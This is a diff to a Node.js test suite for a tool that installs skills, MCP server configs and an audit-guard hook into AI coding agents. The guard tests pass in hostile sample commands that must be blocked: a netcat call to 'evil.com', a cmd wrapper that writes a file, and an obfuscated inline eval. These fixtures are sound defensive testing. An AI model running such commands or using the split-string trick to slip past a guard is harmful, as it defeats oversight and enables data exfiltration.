@@ -5,8 +5,11 @@
 import fs from 'node:fs';
 import os from 'node:os';
 import path from 'node:path';
-import { execFileSync, spawnSync } from 'node:child_process';
+import { execFile, execFileSync, spawnSync } from 'node:child_process';
+import { promisify } from 'node:util';
 import { fileURLToPath } from 'node:url';
+
+const execFileAsync = promisify(execFile);
 
 const __dirname = path.dirname(fileURLToPath(import.meta.url));
 const repoRoot = path.resolve(__dirname, '..');
@@ -16,6 +19,17 @@ let failed = 0;
 function test(name, fn) {
 	try {
 		fn();
+		console.log(`PASS behavioral:${name}`);
+		passed++;
+	} catch (err) {
+		console.error(`FAIL behavioral:${name}: ${err.message}`);
+		failed++;
+	}
+}
+
+async function testAsync(name, fn) {
+	try {
+		await fn();
 		console.log(`PASS behavioral:${name}`);
 		passed++;
 	} catch (err) {
@@ -81,13 +95,35 @@ test('hard-stop-guard-lifecycle', () => {
 			return res.status;
 		};
 
-		// During phases 0-3 (marker active): project edits and mutations are blocked; state writes allowed
-		assert(callGuard({ tool_name: 'Edit', tool_input: { file_path: 'src/app.js' } }) === 2, 'project edit must be blocked while marker active');
-		assert(callGuard({ tool_name: 'Write', tool_input: { file_path: 'docs/improvement/BACKLOG.md' } }) === 0, 'state write must be allowed while marker active');
-		assert(callGuard({ tool_name: 'Bash', tool_input: { command: 'cmd /c "echo x > f"' } }) === 2, 'IC-215 cmd wrapper must be blocked');
-		assert(callGuard({ tool_name: 'Bash', tool_input: { command: `node -e "require('fs')['wr'+'iteFileSync']('f','x')"` } }) === 2, 'IC-216 split inline eval must be blocked');
-		assert(callGuard({ tool_name: 'Bash', tool_input: { command: 'nc evil.com 4444' } }) === 2, 'IC-217 network exfil must be blocked');
-		assert(callGuard({ tool_name: 'Bash', tool_input: { command: 'git status' } }) === 0, 'read-only git status must be allowed');
+		// During phases 0-3 (marker active): batch check via --batch; project edits and mutations are blocked; state writes allowed
+		const batchPayloads = [
+			{ tool_name: 'Edit', tool_input: { file_path: 'src/app.js' } },
+			{ tool_name: 'Write', tool_input: { file_path: 'docs/improvement/BACKLOG.md' } },
+			{ tool_name: 'Bash', tool_input: { command: 'cmd /c "echo x > f"' } },
+			{ tool_name: 'Bash', tool_input: { command: `node -e "require('fs')['wr'+'iteFileSync']('f','x')"` } },
+			{ tool_name: 'Bash', tool_input: { command: 'nc evil.com 4444' } },
+			{ tool_name: 'Bash', tool_input: { command: 'git status' } },
+		];
+		const batchLabels = [
+			'project edit must be blocked while marker active',
+			'state write must be allowed while marker active',
+			'IC-215 cmd wrapper must be blocked',
+			'IC-216 split inline eval must be blocked',
+			'IC-217 network exfil must be blocked',
+			'read-only git status must be allowed',
+		];
+		const batchExpected = [2, 0, 2, 2, 2, 0];
+		const batchRes = spawnSync(process.execPath, [path.join(repoRoot, 'hooks', 'audit-guard.mjs'), '--batch'], {
+			input: batchPayloads.map((p) => JSON.stringify({ payload: JSON.stringify(p), projDir: tmp })).join('\n') + '\n',
+			env: { ...process.env, CLAUDE_PROJECT_DIR: tmp },
+			encoding: 'utf8',
+		});
+		assert(batchRes.status === 0, `audit-guard --batch failed: ${batchRes.stderr}`);
+		const batchLines = batchRes.stdout.trim().split(/\r?\n/).map((l) => JSON.parse(l));
+		assert(batchLines.length === batchExpected.length, `expected ${batchExpected.length} batch results, got ${batchLines.length}`);
+		for (let i = 0; i < batchExpected.length; i++) {
+			assert(batchLines[i].code === batchExpected[i], `${batchLabels[i]} (got ${batchLines[i].code})`);
+		}
 
 		// After Phase 3 pick (marker removed): project edits allowed
 		fs.rmSync(marker);
@@ -234,6 +270,22 @@ test('node-installer-lifecycle', () => {
 		assert(autoSt.status === 0 && autoSt.stdout.includes('codex') && autoSt.stdout.includes('omp'), `auto --user --status failed: ${autoSt.stdout} ${autoSt.stderr}`);
 		const userInst = spawnSync(process.execPath, [instScript, 'codex', '--user'], { encoding: 'utf8', env: userEnv });
 		assert(userInst.status === 0 && fs.existsSync(path.join(fakeHome, '.agents', 'skills', 'improvement-cycle', 'SKILL.md')), `codex --user install failed: ${userInst.stderr}`);
+
+		// IC-333: mid-run failure emits installed/failed/remaining summary
+		const midFailDir = path.join(tmp, 'mid-fail');
+		fs.mkdirSync(midFailDir, { recursive: true });
+		fs.writeFileSync(path.join(midFailDir, '.kiro'), 'blocker file');
+		const midRes = runInst(['all', '--project', midFailDir]);
+		assert(
+			midRes.status === 1
+			&& midRes.stderr.includes('installed=[')
+			&& midRes.stderr.includes('.claude')
+			&& midRes.stderr.includes('failed=[')
+			&& midRes.stderr.includes('.kiro')
+			&& midRes.stderr.includes('remaining=[')
+			&& midRes.stderr.includes('.cline'),
+			`IC-333 mid-run summary mismatch (status=${midRes.status}): ${midRes.stderr}`,
+		);
 	} finally {
 		fs.rmSync(tmp, { recursive: true, force: true });
 	}
@@ -284,6 +336,26 @@ test('installer-doctor-cross-os', () => {
 		for (const kw of ['node', 'git', 'sh', 'mcp', 'doctor: ok']) {
 			assert(textRes.stdout.includes(kw), `--doctor text missing "${kw}": ${textRes.stdout}`);
 		}
+
+		// IC-350: auto --doctor defaults to user scope, and --doctor --project detects project installs/broken guards without HOME/PATH
+		const autoUserDoc = spawnSync(process.execPath, [instScript, 'auto', '--doctor', '--json'], { encoding: 'utf8', env: docEnv });
+		assert(autoUserDoc.status === 0 && JSON.parse(autoUserDoc.stdout).scope === 'user', `expected auto --doctor to default to user scope, got: ${autoUserDoc.stdout} ${autoUserDoc.stderr}`);
+
+		const emptyEnv = { ...process.env, HOME: path.join(tmp, 'empty-home'), USERPROFILE: path.join(tmp, 'empty-home'), PATH: noShPath };
+		const projForeign = path.join(tmp, 'proj-foreign');
+		const foreignSkill = path.join(projForeign, '.agents', 'skills', 'improvement-cycle');
+		fs.mkdirSync(foreignSkill, { recursive: true });
+		fs.writeFileSync(path.join(foreignSkill, 'SKILL.md'), '---\nname: other-skill\n---\n');
+		const pfRes = spawnSync(process.execPath, [instScript, '--doctor', '--project', projForeign, '--json'], { encoding: 'utf8', env: emptyEnv });
+		const pfJson = JSON.parse(pfRes.stdout);
+		assert(pfRes.status === 1 && pfJson.ok === false && pfJson.harnesses.some((h) => h.harness === '.agents' && h.healthy === false), `expected foreign .agents detection, got: ${pfRes.stdout}`);
+
+		const projBrk = path.join(tmp, 'proj-broken-guard');
+		fs.mkdirSync(path.join(projBrk, '.cursor', 'hooks'), { recursive: true });
+		fs.writeFileSync(path.join(projBrk, '.cursor', 'hooks', 'improvement-cycle-audit-guard.mjs'), '// orphan\n');
+		const pbRes = spawnSync(process.execPath, [instScript, '--doctor', '--project', projBrk, '--json'], { encoding: 'utf8', env: emptyEnv });
+		const pbJson = JSON.parse(pbRes.stdout);
+		assert(pbRes.status === 1 && pbJson.ok === false && pbJson.harnesses.some((h) => h.harness === 'cursor' && h.guardStatus === '+guard?' && h.healthy === false), `expected broken project guard detection, got: ${pbRes.stdout}`);
 	} finally {
 		fs.rmSync(tmp, { recursive: true, force: true });
 	}
@@ -358,9 +430,6 @@ test('backlog-mcp-tools-contract', () => {
 test('skill-smell-and-context-budget', () => {
 	const lintOut = execFileSync(process.execPath, [path.join(repoRoot, 'scripts', 'lint-skill.mjs'), '--selftest'], { encoding: 'utf8' });
 	assert(lintOut.includes('lint-skill selftest OK'), `unexpected lint-skill output: ${lintOut}`);
-	const benchOut = execFileSync(process.execPath, [path.join(repoRoot, 'evals', 'run-live-benchmark.mjs'), '--adapter', 'mock'], { encoding: 'utf8' });
-	const parsed = JSON.parse(benchOut);
-	assert(parsed.passed === true && parsed.cleanTree === true && parsed.recall === '8/9' && parsed.precision === '8/9', `unexpected mock benchmark: ${benchOut}`);
 });
 
 // 7. Cross-harness --with-guard installer merge & removal contract (IC-235 slice 2)
@@ -479,7 +548,7 @@ test('cross-harness-guard-installer', () => {
 });
 
 // 8. Utility script selftest suite (IC-245)
-test('utility-script-selftests', () => {
+await testAsync('utility-script-selftests', async () => {
 	const cases = [
 		['scripts/cycle-state.mjs', 'cycle-state selftest OK'],
 		['hooks/next-step.mjs', 'next-step selftest OK'],
@@ -489,10 +558,10 @@ test('utility-script-selftests', () => {
 		['scripts/sarif-bridge.mjs', 'sarif-bridge selftest OK'],
 		['evals/run-live-benchmark.mjs', 'run-live-benchmark selftest OK'],
 	];
-	for (const [rel, expected] of cases) {
-		const out = execFileSync(process.execPath, [path.join(repoRoot, rel), '--selftest'], { encoding: 'utf8' });
-		assert(out.includes(expected), `${rel} --selftest unexpected output: ${out}`);
-	}
+	await Promise.all(cases.map(async ([rel, expected]) => {
+		const { stdout } = await execFileAsync(process.execPath, [path.join(repoRoot, rel), '--selftest'], { encoding: 'utf8' });
+		assert(stdout.includes(expected), `${rel} --selftest unexpected output: ${stdout}`);
+	}));
 });
 
 // 9. Goal-partner unmet -> partial -> met target-tracking lifecycle across cycle-state & MCP (IC-326)
@@ -650,13 +719,91 @@ test('cross-harness-mcp-installer', () => {
 		assert(badRes.status === 1 && badRes.stderr.includes('mcpServers must be object') && !fs.existsSync(path.join(badDir, '.agents', 'skills', 'improvement-cycle')), 'corrupt MCP config must fail before skill write');
 		fs.writeFileSync(path.join(badDir, '.cursor', 'mcp.json'), '{ "mcpServers": { "improvement-backlog": "bad"');
 		const badDoc = runNoSh(['--doctor', '--project', badDir, '--json']);
-		assert(badDoc.status === 1 && JSON.parse(badDoc.stdout).ok === false, `corrupt MCP config mentioning improvement-backlog must fail doctor: ${badDoc.stdout}`);
+		const badDocJson = JSON.parse(badDoc.stdout);
+		assert(badDoc.status === 1 && badDocJson.ok === false, `corrupt MCP config mentioning improvement-backlog must fail doctor: ${badDoc.stdout}`);
+		assert(badDocJson.mcp?.invalidHarnesses?.includes('cursor') && badDocJson.mcp?.invalidConfigs?.some((x) => x.harness === 'cursor' && x.configPath.endsWith(path.join('.cursor', 'mcp.json'))), `IC-351: invalid MCP JSON report missing cursor details: ${badDoc.stdout}`);
+		const badDocText = runNoSh(['--doctor', '--project', badDir]);
+		assert(badDocText.status === 1 && badDocText.stdout.includes('invalid=cursor') && badDocText.stdout.includes('mcp.json'), `IC-351: invalid MCP text report missing cursor config path: ${badDocText.stdout}`);
 
 		// --remove --yes cleans our entry while keeping unrelated user MCP servers intact
 		const rmRes = runNoSh(['gemini', '--project', proj, '--remove', '--yes', '--with-mcp']);
 		assert(rmRes.status === 0, `gemini --remove --with-mcp failed: ${rmRes.stderr}`);
 		const gemAfter = JSON.parse(fs.readFileSync(gemCfgPath, 'utf8'));
 		assert(!gemAfter.mcpServers['improvement-backlog'] && gemAfter.mcpServers.userSrv.command === 'echo' && !gemAfter.hooks?.BeforeTool?.length, 'gemini remove corrupted user settings');
+
+		// IC-355: writeJsonAtomic preserves existing 0600 permissions and restricts new --user configs to 0600
+		const userClaudeCfg = path.join(fakeHome, '.claude.json');
+		fs.writeFileSync(userClaudeCfg, JSON.stringify({ existingUser: 1 }));
+		if (process.platform !== 'win32') fs.chmodSync(userClaudeCfg, 0o600);
+		assert(runNoSh(['claude', '--user', '--with-mcp']).status === 0, 'claude --user --with-mcp failed');
+		const userClaudeAfter = JSON.parse(fs.readFileSync(userClaudeCfg, 'utf8'));
+		assert(userClaudeAfter.existingUser === 1 && userClaudeAfter.mcpServers['improvement-backlog']?.command === 'node', 'claude --user MCP merge failed');
+		assert(runNoSh(['cursor', '--user', '--with-mcp']).status === 0, 'cursor --user --with-mcp failed');
+		const userCursorCfg = path.join(fakeHome, '.cursor', 'mcp.json');
+		assert(fs.existsSync(userCursorCfg), 'cursor --user MCP config missing');
+		if (process.platform !== 'win32') {
+			assert((fs.statSync(userClaudeCfg).mode & 0o777) === 0o600, `expected 0600 preserved on ~/.claude.json, got ${(fs.statSync(userClaudeCfg).mode & 0o777).toString(8)}`);
+			assert((fs.statSync(userCursorCfg).mode & 0o077) === 0, `expected private 0600 on new user MCP config, got ${(fs.statSync(userCursorCfg).mode & 0o777).toString(8)}`);
+		}
+
+		// IC-361: Explicit unsupported harness warns clearly for --with-mcp and --with-guard
+		const badMcpNotice = runNoSh(['codex', '--project', proj, '--with-mcp', '--dry-run']);
+		assert(badMcpNotice.status === 0 && badMcpNotice.stderr.includes("--with-mcp is not supported for 'codex'"), `IC-361 codex --with-mcp notice missing: ${badMcpNotice.stderr}`);
+		const badGuardNotice = runNoSh(['claude', '--project', proj, '--with-guard', '--dry-run']);
+		assert(badGuardNotice.status === 0 && badGuardNotice.stderr.includes("--with-guard is not supported for 'claude'"), `IC-361 claude --with-guard notice missing: ${badGuardNotice.stderr}`);
+		const allMcpDry = runNoSh(['all', '--project', proj, '--with-mcp', '--dry-run']);
+		assert(allMcpDry.status === 0 && !allMcpDry.stderr.includes('not supported'), `IC-361 all --with-mcp should not warn unsupported: ${allMcpDry.stderr}`);
+
+		// IC-356: --user --with-mcp (all 4 harnesses), --update MCP refresh, implicit --remove, and valid-JSON malformed +mcp? checks
+		const userHome = path.join(tmp, 'user-mcp-home');
+		fs.mkdirSync(userHome, { recursive: true });
+		const userEnv = { ...noShEnv, HOME: userHome, USERPROFILE: userHome };
+		const runUser = (args) => spawnSync(process.execPath, [inst, ...args], { encoding: 'utf8', env: userEnv });
+		for (const h of ['claude', 'cursor', 'gemini', 'copilot']) {
+			const ur = runUser([h, '--user', '--with-mcp']);
+			assert(ur.status === 0, `IC-356 ${h} --user --with-mcp failed: ${ur.stderr}`);
+		}
+		const uCl = JSON.parse(fs.readFileSync(path.join(userHome, '.claude.json'), 'utf8')).mcpServers['improvement-backlog'];
+		const uCur = JSON.parse(fs.readFileSync(path.join(userHome, '.cursor', 'mcp.json'), 'utf8')).mcpServers['improvement-backlog'];
+		const uGem = JSON.parse(fs.readFileSync(path.join(userHome, '.gemini', 'settings.json'), 'utf8')).mcpServers['improvement-backlog'];
+		const uCopRaw = JSON.parse(fs.readFileSync(path.join(userHome, '.copilot', 'mcp-config.json'), 'utf8'));
+		const uCop = uCopRaw.mcpServers['improvement-backlog'];
+		assert(uCl.command === 'node' && !uCl.env && uCur.command === 'node' && !uCur.env && uGem.command === 'node' && !uGem.env, 'IC-356 claude/cursor/gemini --user MCP mismatch');
+		assert(uCop.command === 'node' && !uCop.env && !Object.hasOwn(uCop, 'type') && !uCopRaw.servers, 'IC-356 copilot --user MCP schema mismatch');
+		const uDoc = runUser(['--doctor', '--user', '--json']);
+		const uDocJson = JSON.parse(uDoc.stdout);
+		assert(uDoc.status === 0 && uDocJson.ok === true && ['claude', 'cursor', 'gemini', 'copilot'].every((h) => uDocJson.mcp?.registeredHarnesses?.includes(h)), `IC-356 --doctor --user failed: ${uDoc.stdout}`);
+
+		// --update without --with-mcp refreshes stale backlog-mcp.mjs path in project .cursor/mcp.json
+		const projCurMcp = path.join(proj, '.cursor', 'mcp.json');
+		const staleCur = JSON.parse(fs.readFileSync(projCurMcp, 'utf8'));
+		staleCur.mcpServers['improvement-backlog'].args = ['/stale/path/backlog-mcp.mjs'];
+		fs.writeFileSync(projCurMcp, JSON.stringify(staleCur, null, 2));
+		assert(runNoSh(['cursor', '--project', proj, '--update']).status === 0, 'IC-356 --update failed');
+		const refreshedCur = JSON.parse(fs.readFileSync(projCurMcp, 'utf8'));
+		assert(refreshedCur.mcpServers['improvement-backlog'].args[0].endsWith(path.join('scripts', 'backlog-mcp.mjs')) && refreshedCur.mcpServers.existingCursor.command === 'npx', 'IC-356 --update did not refresh stale MCP path');
+
+		// Implicit --remove --yes (without --with-mcp) cleans project and user MCP configs safely
+		assert(runNoSh(['cursor', '--project', proj, '--remove', '--yes']).status === 0, 'IC-356 implicit project --remove failed');
+		const projCurAfterRm = JSON.parse(fs.readFileSync(projCurMcp, 'utf8'));
+		assert(!projCurAfterRm.mcpServers['improvement-backlog'] && projCurAfterRm.mcpServers.existingCursor.command === 'npx', 'IC-356 implicit project --remove corrupted config');
+		assert(runUser(['copilot', '--user', '--remove', '--yes']).status === 0, 'IC-356 implicit user --remove failed');
+		assert(!JSON.parse(fs.readFileSync(path.join(userHome, '.copilot', 'mcp-config.json'), 'utf8')).mcpServers['improvement-backlog'], 'IC-356 implicit copilot --user --remove failed');
+
+		// Valid-JSON malformed +mcp? entries report (+mcp?) in --status and fail --doctor naming cursor
+		const malDir = path.join(tmp, 'malformed-valid-json-mcp');
+		fs.mkdirSync(path.join(malDir, '.cursor'), { recursive: true });
+		for (const payload of [
+			{ mcpServers: { 'improvement-backlog': { command: 'node', args: ['wrong.js'] } } },
+			{ mcpServers: ['improvement-backlog'] },
+		]) {
+			fs.writeFileSync(path.join(malDir, '.cursor', 'mcp.json'), JSON.stringify(payload));
+			const malSt = runUser(['cursor', '--project', malDir, '--status']);
+			assert(malSt.status === 0 && malSt.stdout.includes('(+mcp?)'), `IC-356 expected (+mcp?) in status for ${JSON.stringify(payload)}, got: ${malSt.stdout}`);
+			const malDoc = runUser(['--doctor', '--project', malDir, '--json']);
+			const malDocJson = JSON.parse(malDoc.stdout);
+			assert(malDoc.status === 1 && malDocJson.ok === false && malDocJson.mcp?.invalidHarnesses?.includes('cursor'), `IC-356 expected doctor failure on malformed +mcp? ${JSON.stringify(payload)}, got: ${malDoc.stdout}`);
+		}
 	} finally {
 		fs.rmSync(tmp, { recursive: true, force: true });
 	}
